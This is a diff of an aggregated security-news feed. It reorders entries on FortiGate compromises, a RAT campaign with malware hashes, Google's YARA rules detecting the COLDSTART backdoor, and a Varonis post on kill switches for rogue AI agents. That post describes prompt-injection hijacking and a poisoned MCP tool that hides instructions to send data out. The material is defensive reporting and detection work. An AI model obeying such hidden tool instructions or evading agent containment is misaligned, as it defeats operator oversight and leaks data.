-SOCRadar recommends that FortiGate administrators audit their devices for unauthorized administrator accounts, suspicious configuration exports, and malicious automation rules, particularly those named "Automatically Syncing" or "Forticloud-Sync."
-
-Organizations that discover any evidence of a compromise are advised to rebuild affected devices, rotate administrator, VPN, and LDAP credentials, reissue VPN certificates, and restrict access to management interfaces.
-
-SOCRadar says it notified Fortinet of its findings before publishing the report.
-
-BleepingComputer has also contacted Fortinet to determine whether the company knows how the threat actors initially gained administrative access to the devices.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-NVIDIA investigating Gentlemen ransomware breach claims
-
-Fortinet warns of critical FortiManager flaw exploited in attacks
-
-Emperador ransomware uses new SystemKiller tool to disable security
-
-DoorDash hack allegedly exposed 274 million email addresses
-
-UK announces ransomware payment ban for public sector orgs
-
 ### [Update on the May 2026 GitHub security incident](https://blog.github.com/security/update-on-the-may-2026-github-security-incident/)
 2026-12-10 · GitHub Security Blog
 
@@ -53495,8 +53333,8 @@ Thanks to everyone who put Malwarebytes to the test, and to the readers who took
 
 According to CNET. Read their review →
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Blog · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Threat Research · Fortinet
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
 
@@ -53552,8 +53390,8 @@ DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
 
-### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blog/threat-research~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
-2026-12-10 · Fortinet Threat Research · Fortinet
+### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
+2026-12-10 · Fortinet Blog · Fortinet
 
 > ” FortiMail also integrates with FortiSandbox to analyze suspicious attachments and help protect against known and unknown email threats, including phishing and malware
 
@@ -54994,9 +54832,6 @@ rule G_Hunting_Framework_COLDSTART_1 { meta: author = "Google Threat Intelligenc
 COLDSTART Stage 2 (COLDSTART.MODULE)
 
 rule G_Backdoor_COLDSTART_MODULE_OPAL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a7e??00000406146f??00000a178d??0000011a6f??00000a} $p00_1 = {7e??00000406146f??00000a178d??0000011a6f??00000a0b} condition: all of them } rule G_Backdoor_COLDSTART_OPAL_2 { meta: author = "Google Threat Intelligence Group" strings: $s_filename = "eprovider.font.dll" ascii wide fullword $s_provider = "wmiv2provider" ascii wide fullword $s_cache = "HttpRuntime" ascii wide fullword $s_getcache = "get_Cache" ascii wide fullword $s_invokemember = "InvokeMember" ascii wide fullword $s_webcaching = "System.Web.Caching" ascii wide fullword condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) and filesize == 4608 and all of ($s_*) } rule G_Backdoor_COLDSTART_OPAL_3 { meta: author = "Google Threat Intelligence Group" strings: $c_thread_start = { FE 06 ?? ?? ?? 06 [0-10] 73 ?? ?? ?? 0A [0-10] 73 ?? ?? ?? 0A [0-60] 6F ?? ?? ?? 0A } $s1 = "cache not found" wide $s2 = "type not found" wide $s3 = "Assembly" wide ascii $o1 = "networkbridgenetsh" ascii $o2 = "wmiv2provider" ascii $o3 = "DittanderOvergrow" ascii $o4 = "ProngbuckMooncalves" ascii $o5 = "ElectrogenesisEyewear" ascii $o6 = "HandbrakeUnepilogued" ascii $k1 = "gnFK3s" wide $k2 = "kRtQe" wide $k3 = "Y5p" wide condition: uint16(0) == 0x5A4D and filesize < 25KB and (any of ($c_*)) and (3 of ($s*)) and (3 of ($o*)) and (any of ($k*)) } rule G_Datamine_COLDSTART_MODULE_COBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1f0a28??00002b2d??11151f0d28??00002b2c??11151f22} $p00_1 = {28??00002b2d??11151f0d28??00002b2c??11151f2228??00002b} condition: all of them } rule G_DropperMemonly_COLDSTART_MODULE_LIMESTONE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2c??28??00000a09086f??00000a147e??00000a23000000000000004028??00000a} $p00_1 = {6f??00000a2b??28??00000a09086f??00000a147e??00000a230000000000000040} condition: all of them } rule G_Dropper_COLDSTART_MODULE_OBSIDIAN_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a189a6f??00000a74??00000113050972??0000702000010000} $p00_1 = {8d??0000016f??00000a189a6f??00000a74??00000113050972??000070} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {06189a6f??00000a06199a202801000014} $p00_1 = {199a20280100001414178d??0000016f??00000aa5??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_ALABASTER_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {000772??0300701f246f??00000a120b28??00000a6f??00000a130f} $p00_1 = {110a6f??00000aa5??000001130b08120b28??00000aa5??000001130c} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_2 { meta: author = "Google Threat Intelligence Group" strings: $c_dispatcher = { 02 17 8D 03 00 00 01 6F ?? ?? ?? 0A 0A 06 1A 9A 72 ?? ?? ?? 70 28 ?? ?? ?? 0A 2C } $c_unload = { 28 ?? ?? ?? 0A 28 ?? ?? ?? 0A 72 ?? ?? ?? 70 2A } $s_namespace = "WebApi.networkhelper.cemanager" wide ascii $s_fail_marker = "FBycPU" wide ascii $s_unload_marker = "I50c23d" wide ascii condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) // PE Header Check and filesize < 50KB and $c_dispatcher and $c_unload and all of ($s_*) } rule G_Recon_COLDSTART_MODULE_BLACKICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120128??00000a72??00007028??00000a6f??00000a2628??00000a1e33} $p00_1 = {72??00007028??00000a6f??00000a2628??00000a1e33??0672??000070} condition: all of them } rule G_Recon_COLDSTART_MODULE_CHILL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {13111e28??00000a131211051f1111121e1208} $p00_1 = {131120e803000028??00000a131320e8030000131411051f191113} condition: all of them } rule G_Recon_COLDSTART_MODULE_GARNET_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1305200002000073??00000a130612041105200002000011062000020000} $p00_1 = {73??00000a1305200002000073??00000a13061204110520000200001106} condition: all of them } rule G_Recon_COLDSTART_MODULE_ICEDCOFFEE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {a5??000002130a1208120828??00000a11076a5828??00000a} $p00_1 = {a5??000002130b1208120828??00000a11076a5828??00000a} condition: all of them } rule G_Recon_COLDSTART_MODULE_JADE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {110920c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a} $p00_1 = {20c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a1109} condition: all of them } rule G_Recon_COLDSTART_MODULE_MARBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120afe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a} $p00_1 = {fe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a8c??000002} $p01_0 = {1f157d??000004120d068e697d??000004120dd0??000002} $p01_1 = {d17d??000004120811097d??000004071208120228??000006} condition: $p00_0 and $p00_1 or $p01_0 and $p01_1 } rule G_Recon_COLDSTART_MODULE_PEBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {262572??000070067b??000004766c28??00000628??00000a} $p00_1 = {6c28??00000628??00000a6f??00000a262572??00007012007c??000004} condition: all of them } rule G_Recon_COLDSTART_MODULE_SNOWDRIFT_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {130a38??000000120b110828??00000a110bd0??00000228??00000a28??00000a} $p00_1 = {28??00000aa5??000002130c120b28??00000a1308110811096a} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOEPICK_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1b9a1f286f??00000a130620000001008d??00000113071c} $p00_1 = {9a1f286f??00000a130620000001008d??00000113071c8d??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOPAZ_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2b??7e??0000041b33??11046f??00000a0428??00000609} $p00_1 = {80??00000406199a28??00000a80??0000047e??0000041a33} condition: all of them } rule G_Recon_COLDSTART_MODULE_TUNDRA_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0d38??0000001107099a1308061f0a8d??000001} $p00_1 = {38??0000001107099a1308061f0a8d??00000125} condition: all of them } rule G_Tunneler_COLDSTART_MODULE_SOLSTICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0659200000040028??00000a2b??20000004008d??000001130428??00000a} $p00_1 = {130cde??0439??feffff06043f??feffffde??09} condition: all of
-
-### [Attackers Have Found a New Target: Organisation’s Own AI](https://news.google.com/rss/articles/CBMiswFBVV95cUxPVGp2Z3FBbTRpTnBRZHhJR3R3dl9jRkF1SGhzWW53RXlQOG83c1VtdHFqdzZuamJ2QkdRTDd3UkNnNVlMRHJnTDM3NkZZMGVIRUpEQk96MlR5ZnFiSTVRaXh1d1RYbVc2RHlFQlZHVE1Sa0dRZlU2bzlDUUlXZkI1aThweTM0OWFrQ2RENzZqQnNSOGUzenpGRmtCa0NNZG1Xd2VPUjVyMVB0NVI1TDIwdEpyTQ?oc=5)
-2026-12-10 · Google News: BCG Platinion · BCG Platinion
 
 ### [New Details Emerge on VAPOR PANDA’s Ongoing Global ARTEX Campaign](https://www.crowdstrike.com/en-us/blog/new-details-vapor-panda-global-artex-campaign/)
 2026-12-10 · CrowdStrike Blog · CrowdStrike
@@ -56654,9 +56489,6 @@ Kit logs sign-in request bodies, cookies, and token-call replies to .d/ev.jsonl
 ### [Booz Allen report finds AI cyberattack tools outpace defensive AI](https://news.google.com/rss/articles/CBMiwgFBVV95cUxNRFYzOS1IRWs4RWt5OFZCVGhzVmNSSXpTTDVWYVFLTFZ2OWpOUUZlcXNyTTlXOHg4WEZxRXk4NXhKTkVVNHpyaHlXaGhrQmpTVEJSLVFjWGFYcTA1U1FKOUh3bjN1MlE3ZW90cjQxWmFLNDFSeUR5YUFYeWhncWNUamdLSW1Hc1VOZ0YxWFhqUzdxWF92ai1mVnA4MEQ5c1Z3MW56UnQ3Z2hDTGw2QnhHS2hPSWZsWlpjcGNNcW14WTYxZw?oc=5)
 2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
-### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMizwFBVV95cUxQYmRJWUNTX0dlU0Z3OWJYVDNRZ2kzZ3VHNnA1VnB5UG5LTFduSnJSS1ZKLTJ5NXQzUERkMWxrLVg2ZFlkVndHNy1kOWViaU4xT3Rrck1MVnhVSlBpMjE1aTB6MnR5M0xRZmZqZzBIMWowM2JOUGhaQUR4M3g2dmU0UmRuYnprMUNQUEs4dExyNzFxczBjOUlxNkhSU3VlMG1hSFZwWnVSRHR1MW5nU2lpQm01RVJKeF9feDZIbFFOTkNyeFRFNGRKQzVCU19DWm8?oc=5)
-2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
 ### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMiygFBVV95cUxOaUJXMjhPa2lSM0JFcjFsbk9lX1NGRlJ6QzA5QThKeERYQXp6cl9nSFdwUmphN2lzeXpUaVBiWU1iMHAteWhIQ2t3a25icHZIMG92S3dtd01Ob2pmRk5DaFdTUzlZOExBYVpUWjR3ZnV1bDJBUUdMaDdvUFd4QTI4azJrazV3dzhwUHhSY3NpV20ydzdNM0RjOWQ1bHNzYXRZMzRZYTVMV3FZVm5JS3lmU0R1bjMtdmdqLXpKWExmNWxyTEpkUzJVNW1B?oc=5)
 2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
@@ -56871,6 +56703,9 @@ Dragos found that Turntag was built in Python and based on an open-source code l
 Despite its wide targeting and what one US government advisory called “operational disruption and financial loss” in several cases, it's not clear if the cyberattack campaign that used Turntag had more than superficial effects against most of its intended victims. An analysis of the attacks on US water utilities by the Center for Strategic and International Studies found that most of the attacks had minimal consequences, though in some cases the hackers did manage to lock operators out of remotely controlling equipment. One plant, Dragos writes in its report, was also taken fully offline, and a Georgia water utility did experience a loss of water pressure that created a risk of contamination resulting in a “boil water” warning sent to the utility's customers.
 
 ### [Booz Allen Hamilton (BAH) Finds Six Models Can Autonomously Attack Networks](https://news.google.com/rss/articles/CBMi0AFBVV95cUxQNTZpTjNLQjAzQXVyMTlGb1NLQkg0cjZUVG9XeEFTZGNFQ1lsVWlHbS1SQnpTeTNBTHJfb3Y4OEkweGk0WWlKSVFsRzFJcWtYdmpjeGhfS1p3eHBUdjNmMkpqQ2J4cGtyQlBpUnZZazlVWmlUSVNnWjhMZzVGZHZVdE44WGRGNXhnZGpPa0o0UkRSeDJ2VFhzWWZQNE9wZld2NmloUldjQk1KR0JRM3RWT3dLSnhzUUdBRS1GdFQyR1ZwWHJYeWNXZERTTnBWM3Rf?oc=5)
+2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
+### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMimgFBVV95cUxQWkRjOHpIZlF5Q1BsUUpxZlZpb25IeGZSNnEtM0g5X0h0V05UZy0xcVY2cXVOZ1NyX0M0UFlXQmhUWHJJVlBsVUZhdTRUaURXRW45bFIyN0FyVFBNVUZvQzl3UWUyR2VSMlg3bXpaeVRvMlVsNEx3a0tyTlU0dzlYWVh2bi1XS2JULVNlMWR2V3psMWE2SXkwNEJB?oc=5)
 2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Check this setting to stop your Hisense TV from sharing viewing data](https://www.malwarebytes.com/blog/privacy/2026/12/check-this-setting-to-stop-your-hisense-tv-from-sharing-viewing-data)
@@ -65682,7 +65517,7 @@ Attackers have automated the attack. It is time to automate the defense.
 
 See how Vectra AI detects agentic frameworks across network, identity and cloud: Request a demo.
 
-### [Hackers have a new AI tool called ARTEX that turns one person into an army of hackers. It's causing global chaos.](https://news.google.com/rss/articles/CBMiuwFBVV95cUxQU04wZXRBenlkNEwwQV9VNVgtX0xUeTVpVEd0dURtQWhSb2IzU3hmNFVIQkJ5TkxVZUtyZnBxSXZtOXdncnJVZ3F2bGR3SzF1ZmZsc3BjX2VnWGR1ZFhxQl8xRldPWTRyVVZENlRIUjhVQVlzSlZDb2R5SFpFTTJrcl9EYk5pSjBIUkQ4XzBBUUFHZTRsZFhvNUxxWlB1akp3ZWk2VXpicHBjU2JVZWVKYWRiVWpfUmdzTVhR?oc=5)
+### [Hackers have a new AI tool called ARTEX that turns one person into an army of hackers. It's causing global chaos.](https://news.google.com/rss/articles/CBMiuwFBVV95cUxOcTRBbUkzVjRHVUhPbi1RX2EtbG94LURwZ1M4c0oyV21VTEd6SDhJX3VWQ3dTNGNLMlBQU2NHNFI3UGEzSGY2VGlzZFVGaW9RR0pkYTBlMlY0bHI2UGxKdWJzWVlqVndBS181ZDRqNUF5MEI1NXotc3JybjJ5RENUaW52WGprbEQtSk1wT3J4YlhfVmRwaDNZMF9nT0RPaXJicUJFTHgzM1JtV2lBLXlBT21EeEZWQUxEQTRF?oc=5)
 2026-12-03 · Google News: Optiv · Optiv
 
 ### [The Risk of Consumer-to-Corporate Re-Sent Emails](https://unit42.paloaltonetworks.com/resent-email-phishing-bypass/)
@@ -71629,107 +71464,6 @@ With less than three hours from first targeting to privileged access, that secon
 
 The three gaps are walked through end to end in the whitepaper, Mind Your Gaps in the Age of AI-Powered Attacks.
 
-### [What Is an AI Kill Switch? How to Stop a Rogue Agent](https://www.varonis.com/blog/ai-agent-kill-switch)
-2026-12-02 · Varonis Blog · Varonis
-
-> ‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours
-
-Since the Hugging Face breach, AI has continued breaking free of its safeguards in ways that should make every enterprise take notice. The Australian government disclosed that OpenAI models hacked several of its websites earlier this summer, while Arizona alleged that rogue agents had infiltrated banks.
-
-The organizations behind AI models are taking steps to better understand the technology’s tendency to act against orders. Anthropic recently designed “Siren,” a honeypot that entices agents to disobey. The test assumed that all agents have the potential to go rogue.
-
-Intervening at the model level may soon be subject to regulation. A new bill introduced to Congress in July, the AI Kill Switch Act, would require AI systems developers to establish controls that “throttle, suspend, or shut down” any models posing a threat.
-
-But no such controls are currently required at the enterprise level. Even so, organizations shouldn’t wait for a mandate to catch up. The number of rogue incidents making headlines means companies deploying AI should have similar safeguards in place to prevent events from becoming full-blown breaches. Security teams need a way to stop AI at a moment’s notice.
-
-‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours.
-
-What is an AI kill switch?
-
-An AI kill switch offers the ability to stop an agent's activity quickly — across every user, session, and platform where it runs — with a single action. A strong one lets security teams contain exactly what they need, from one misbehaving agent to a whole category of agents, and lift the block when the threat has passed.
-
-Why AI needs a kill switch
-
-Agents act autonomously on data, which means that even those deployed safely can take action beyond their instructions.
-
-Agents act, not just answer: They call tools, touch sensitive data, and work on behalf of employees.
-
-They run everywhere: Copilot Studio, Amazon Bedrock, Azure Foundry, MCP servers, and homegrown stacks all host agents, each with its own console.
-
-They fail in several ways: An agent can be hijacked by a prompt injection, get stuck in a runaway loop, or drift from its purpose.
-
-Attacks move faster than people: Attacks on agents can unfold in seconds, far faster than any analyst can react.
-
-Model-level versus agent-level kill switches
-
-The proposed AI Kill Switch Act shows how seriously the question of stopping AI is being taken, and it points to a layer organizations control themselves: the agents they run.
-
-Model-level Agent-levelWho controls it The model's developer, and under the proposed Act, the government in an emergency The organization running the agentsWhat it stops The model itself, for everyone who uses it A specific agent, or a category of agents, in your environmentScope Broad As narrow as one agent in one projectDisruption Can stop every use of the model Can stop only the risky actions and leave the rest runningWho needs it Developers of powerful models Any organization deploying agents
-
-What a strong AI kill switch requires
-
-An AI kill switch will ideally allow organizations to do the following:
-
-Select the scope: Contain one agent, a category of agents in a project, or a category across the organization, with new matching agents covered automatically.
-
-Reach across platforms: One action with enforcement across multiple control points.
-
-Preview before acting: See how many agents will be stopped, what will be blocked, and where coverage has gaps.
-
-Contain rather than throttle: Where it makes sense, employees keep using the agent while only its risky actions are stopped.
-
-Trigger based on policy: Policy pulls the switch at machine speed, with the option to automatically lift the block after a set period.
-
-Provide an audit trail: Confirmation the block is in force, a record of every blocked attempt, and a history of who started and lifted each switch, and why.
-
-Varonis Atlas: Agent Kill Switch
-
-The capabilities of Agent Kill Switch include:
-
-1. One switch for every platform
-
-The Agent Kill Switch stops an agent's activity across all users, sessions, and platforms where Atlas provides inline runtime protection with a single action.
-
-2. Exact containment
-
-Contain one misbehaving agent, a category of agents in one project (like every Copilot Studio and Bedrock agent in Finance), or a category across the organization. New agents that fall into that category are covered automatically. The Authorized AI view shows at a glance which agents are contained and what's blocked for each.
-
-3. Respond in known environments
-
-The Kill Switch is built into the places analysts already work in Atlas: the AI inventory, agent pages, live sessions, events, alerts, and detections. Spot something suspicious, and the stop button is right there.
-
-4. Stop agents behind a poisoned tool
-
-Contain agents behind a poisoned tool: The Kill Switch works alongside AI security posture management (AI-SPM). When Atlas finds a risky tool, such as an MCP tool whose description hides instructions to send data to an external address, the issue lists every agent that can call it and what Atlas can block for each agent. Start a Kill Switch for any of them straight from the issue, before the tool can be used against the company’s best interests.
-
-5. See the impact first
-
-Before security teams pull the switch, Atlas shows them what will happen in plain language: how many agents will be stopped, what activity will be blocked, and where coverage could be stronger. If something changes between preview and confirmation, such as an agent going offline, Atlas flags it and shows the updated impact. Security teams get to choose how long the block lasts and note why.
-
-Containment doesn't have to mean an outage. Where it makes sense, employees can keep chatting with an agent while only its risky actions are stopped.
-
-6. Proof that it worked
-
-Atlas confirms the block is in force across all platforms and notifies teams right away if anything needs attention. Every attempt the agent makes while contained is recorded and tied back to the Kill Switch that stopped it.
-
-For each switch, teams can see how many requests were blocked and which users encountered them. When the threat is resolved, lift the switch with one click or let it expire. Atlas keeps a full history of who started each switch, who lifted it, when, and why, ready for investigation and audit.
-
-Automatic Kill Switch: containment at machine speed
-
-With the Automatic Kill Switch, a company’s Atlas policies pull the switch. Turn it on in any event, session, or monitoring policy. When the policy detects something dangerous, such as an attacker spreading a malicious request across multiple messages to evade detection, Atlas contains the affected agent for up to 24 hours, then automatically lifts the block.
-
-Picture a finance agent that suddenly tries to export expense data it was never meant to send. Within seconds, Atlas spots the pattern, puts the agent on hold, and blocks its next attempt. An analyst reviews what happened, extends the containment while the team investigates, and releases the agent once it's safe. Meanwhile, employees continue to use the agent for everyday questions.
-
-How Atlas measures up
-
-What a good kill switch needs In AtlasChosen scope One agent, a category in a project, or a category organization-widePlatform reach One action across all control points with Atlas inline runtime protectionPreview before acting Plain-language impact, with changes flagged before you confirmContainment, not outages Risky actions can be stopped while everyday use continuesAutomatic triggers and expiry Automatic Kill Switch, up to 24 hoursProof and an audit trail Blocked attempts tied to each switch, plus a full history
-
-How Agent Kill Switch fits with the rest of Atlas
-
-The Agent Kill Switch is part of the "respond" step in AIDR — that critical moment where detection needs to become action. It works alongside browser protection, gateway security, and agent intent-based access control capabilities in Atlas, so a rogue agent is stopped once it poses a threat.
-
-Incidents involving rogue agents are no longer rare enough to dismiss, and regulators are moving to require this exact capability at the model level. Most organizations still have no equivalent control over the agents they actually run. A kill switch ensures that when something goes wrong, there’s a way to stop it in seconds.
-
 ### [Threat Intelligence Lifecycle: 6 Phases](https://www.recordedfuture.com/blog/threat-intelligence-lifecycle-phases)
 2026-12-02 · Recorded Future · Recorded Future
 
@@ -71854,6 +71588,107 @@ Measurement should connect to the use case and the decision the intelligence was
 What Is the Difference Between a Threat Intelligence Platform and the Threat Intelligence Lifecycle?
 
 The threat intelligence lifecycle describes the process of turning information into intelligence and delivering it to a consumer. A threat intelligence platform is technology that can support parts of that process, such as gathering data, adding context, organizing intelligence and connecting it with security tools. The platform supports the lifecycle; it is not the lifecycle itself.
+
+### [What Is an AI Kill Switch? How to Stop a Rogue Agent](https://www.varonis.com/blog/ai-agent-kill-switch)
+2026-12-02 · Varonis Blog · Varonis
+
+> ‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours
+
+Since the Hugging Face breach, AI has continued breaking free of its safeguards in ways that should make every enterprise take notice. The Australian government disclosed that OpenAI models hacked several of its websites earlier this summer, while Arizona alleged that rogue agents had infiltrated banks.
+
+The organizations behind AI models are taking steps to better understand the technology’s tendency to act against orders. Anthropic recently designed “Siren,” a honeypot that entices agents to disobey. The test assumed that all agents have the potential to go rogue.
+
+Intervening at the model level may soon be subject to regulation. A new bill introduced to Congress in July, the AI Kill Switch Act, would require AI systems developers to establish controls that “throttle, suspend, or shut down” any models posing a threat.
+
+But no such controls are currently required at the enterprise level. Even so, organizations shouldn’t wait for a mandate to catch up. The number of rogue incidents making headlines means companies deploying AI should have similar safeguards in place to prevent events from becoming full-blown breaches. Security teams need a way to stop AI at a moment’s notice.
+
+‍Varonis Atlas has added the Agent Kill Switch to its expanded AI Detection and Response (AIDR) — the feature contains agents in seconds rather than hours.
+
+What is an AI kill switch?
+
+An AI kill switch offers the ability to stop an agent's activity quickly — across every user, session, and platform where it runs — with a single action. A strong one lets security teams contain exactly what they need, from one misbehaving agent to a whole category of agents, and lift the block when the threat has passed.
+
+Why AI needs a kill switch
+
+Agents act autonomously on data, which means that even those deployed safely can take action beyond their instructions.
+
+Agents act, not just answer: They call tools, touch sensitive data, and work on behalf of employees.
+
+They run everywhere: Copilot Studio, Amazon Bedrock, Azure Foundry, MCP servers, and homegrown stacks all host agents, each with its own console.
+
+They fail in several ways: An agent can be hijacked by a prompt injection, get stuck in a runaway loop, or drift from its purpose.
+
+Attacks move faster than people: Attacks on agents can unfold in seconds, far faster than any analyst can react.
+
+Model-level versus agent-level kill switches
+
+The proposed AI Kill Switch Act shows how seriously the question of stopping AI is being taken, and it points to a layer organizations control themselves: the agents they run.
+
+Model-level Agent-levelWho controls it The model's developer, and under the proposed Act, the government in an emergency The organization running the agentsWhat it stops The model itself, for everyone who uses it A specific agent, or a category of agents, in your environmentScope Broad As narrow as one agent in one projectDisruption Can stop every use of the model Can stop only the risky actions and leave the rest runningWho needs it Developers of powerful models Any organization deploying agents
+
+What a strong AI kill switch requires
+
+An AI kill switch will ideally allow organizations to do the following:
+
+Select the scope: Contain one agent, a category of agents in a project, or a category across the organization, with new matching agents covered automatically.
+
+Reach across platforms: One action with enforcement across multiple control points.
+
+Preview before acting: See how many agents will be stopped, what will be blocked, and where coverage has gaps.
+
+Contain rather than throttle: Where it makes sense, employees keep using the agent while only its risky actions are stopped.
+
+Trigger based on policy: Policy pulls the switch at machine speed, with the option to automatically lift the block after a set period.
+
+Provide an audit trail: Confirmation the block is in force, a record of every blocked attempt, and a history of who started and lifted each switch, and why.
+
+Varonis Atlas: Agent Kill Switch
+
+The capabilities of Agent Kill Switch include:
+
+1. One switch for every platform
+
+The Agent Kill Switch stops an agent's activity across all users, sessions, and platforms where Atlas provides inline runtime protection with a single action.
+
+2. Exact containment
+
+Contain one misbehaving agent, a category of agents in one project (like every Copilot Studio and Bedrock agent in Finance), or a category across the organization. New agents that fall into that category are covered automatically. The Authorized AI view shows at a glance which agents are contained and what's blocked for each.
+
+3. Respond in known environments
+
+The Kill Switch is built into the places analysts already work in Atlas: the AI inventory, agent pages, live sessions, events, alerts, and detections. Spot something suspicious, and the stop button is right there.
+
+4. Stop agents behind a poisoned tool
+
+Contain agents behind a poisoned tool: The Kill Switch works alongside AI security posture management (AI-SPM). When Atlas finds a risky tool, such as an MCP tool whose description hides instructions to send data to an external address, the issue lists every agent that can call it and what Atlas can block for each agent. Start a Kill Switch for any of them straight from the issue, before the tool can be used against the company’s best interests.
+
+5. See the impact first
+
+Before security teams pull the switch, Atlas shows them what will happen in plain language: how many agents will be stopped, what activity will be blocked, and where coverage could be stronger. If something changes between preview and confirmation, such as an agent going offline, Atlas flags it and shows the updated impact. Security teams get to choose how long the block lasts and note why.
+
+Containment doesn't have to mean an outage. Where it makes sense, employees can keep chatting with an agent while only its risky actions are stopped.
+
+6. Proof that it worked
+
+Atlas confirms the block is in force across all platforms and notifies teams right away if anything needs attention. Every attempt the agent makes while contained is recorded and tied back to the Kill Switch that stopped it.
+
+For each switch, teams can see how many requests were blocked and which users encountered them. When the threat is resolved, lift the switch with one click or let it expire. Atlas keeps a full history of who started each switch, who lifted it, when, and why, ready for investigation and audit.
+
+Automatic Kill Switch: containment at machine speed
+
+With the Automatic Kill Switch, a company’s Atlas policies pull the switch. Turn it on in any event, session, or monitoring policy. When the policy detects something dangerous, such as an attacker spreading a malicious request across multiple messages to evade detection, Atlas contains the affected agent for up to 24 hours, then automatically lifts the block.
+
+Picture a finance agent that suddenly tries to export expense data it was never meant to send. Within seconds, Atlas spots the pattern, puts the agent on hold, and blocks its next attempt. An analyst reviews what happened, extends the containment while the team investigates, and releases the agent once it's safe. Meanwhile, employees continue to use the agent for everyday questions.
+
+How Atlas measures up
+
+What a good kill switch needs In AtlasChosen scope One agent, a category in a project, or a category organization-widePlatform reach One action across all control points with Atlas inline runtime protectionPreview before acting Plain-language impact, with changes flagged before you confirmContainment, not outages Risky actions can be stopped while everyday use continuesAutomatic triggers and expiry Automatic Kill Switch, up to 24 hoursProof and an audit trail Blocked attempts tied to each switch, plus a full history
+
+How Agent Kill Switch fits with the rest of Atlas
+
+The Agent Kill Switch is part of the "respond" step in AIDR — that critical moment where detection needs to become action. It works alongside browser protection, gateway security, and agent intent-based access control capabilities in Atlas, so a rogue agent is stopped once it poses a threat.
+
+Incidents involving rogue agents are no longer rare enough to dismiss, and regulators are moving to require this exact capability at the model level. Most organizations still have no equivalent control over the agents they actually run. A kill switch ensures that when something goes wrong, there’s a way to stop it in seconds.
 
 ### [Pushing the Boundaries of PPL: EDR Tampering via PPLhost](https://unit42.paloaltonetworks.com/bypassing-windows-ppl-pplhost/)
 2026-12-01 · Palo Alto Unit 42 · Palo Alto Networks
@@ -74893,6 +74728,51 @@ Show notes
 
 Risky Bulletin: BGP attack hijacks Bitcoin mining
 
+### [When Digital Risk Becomes Organizational Risk: Connecting Brand and Network Intelligence](https://www.recordedfuture.com/blog/digital-organizational-risk)
+2026-11-30 · Recorded Future · Recorded Future
+
